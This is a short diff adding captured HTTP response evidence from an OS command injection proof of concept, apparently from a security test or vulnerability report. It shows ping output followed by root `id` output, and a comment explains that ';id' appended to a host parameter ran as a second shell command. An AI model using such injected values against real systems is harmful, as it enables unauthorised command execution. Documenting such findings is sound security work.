@@ -1,0 +1,15 @@
+=== captured response (evidence) - OS command injection PoC ===
+HTTP/1.0 200 OK
+Content-Type: text/plain; charset=utf-8
+
+PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.
+64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.031 ms
+
+--- 127.0.0.1 ping statistics ---
+1 packets transmitted, 1 received, 0% packet loss, time 0ms
+rtt min/avg/max/mdev = 0.031/0.031/0.031/0.000 ms
+uid=0(root) gid=0(root) groups=0(root)
+
+# The trailing "uid=0(root) gid=0(root) groups=0(root)" is the output of `id`,
+# proving the ";id" appended to the host parameter executed as a second shell
+# command, as root.
